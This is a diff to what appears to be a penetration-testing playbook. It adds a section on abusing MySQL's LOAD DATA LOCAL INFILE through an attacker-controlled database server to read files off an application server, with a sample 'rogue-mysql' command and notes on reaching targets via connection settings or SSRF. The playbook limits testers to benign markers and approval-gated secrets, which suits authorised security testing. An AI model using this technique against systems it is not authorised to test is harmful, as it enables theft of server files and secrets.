@@ -335,3 +335,22 @@ Confirm a READ by the benign marker's REAL content returning (`/etc/hostname` st
 a planted canary). Confirm UPLOAD→exec by the stored file returning `RS7F3Q` or an OOB callback. Secrets
 (keys, hashes, tokens, env) are approval-gated and must be redacted. No destructive writes, no mass
 exfil, no decompression/pixel-flood DoS. Remove every uploaded file and poisoned log line (cleanup.md).
+
+---
+## Extended arsenal — rogue-DB-server client file-read (MySQL `LOAD DATA LOCAL INFILE`)
+
+A file READ with no traversal and no URL: if the app can be pointed at an ATTACKER-controlled database host (a
+DB-connection setting, a "connect your database" integration, a connection-string field, or SSRF-to-DB), a
+malicious MySQL server abuses the `LOCAL INFILE` protocol handshake to tell the CLIENT to read a file off the
+APP server and send it back — arbitrary local file read, no SQL injection, no `../`.
+```
+# A rogue MySQL server answers the client's query with "send me <file>" instead of data.
+# When the app's MySQL client connects with LOCAL INFILE enabled:
+#   server -> client: "send /etc/hostname"  ; client complies and leaks the file.
+# Point the target at it via whatever sets the DB host/port (integration form, import config, SSRF-reachable host).
+rogue-mysql --file /etc/hostname      # benign marker FIRST (hostname / a planted canary), never a secret
+```
+Preconditions: the client connects with `LOCAL INFILE` allowed (default-on in many MySQL/MariaDB client stacks)
+AND the app lets you influence the DB host. Confirm benignly with a NON-sensitive marker first; secrets are
+approval-gated + redacted. Reached via a DB-host setting or SSRF-to-DB → cross-ref `ssrf-context`. Distinct from
+SQLi (no query injected) and from `../` traversal (no path sink).
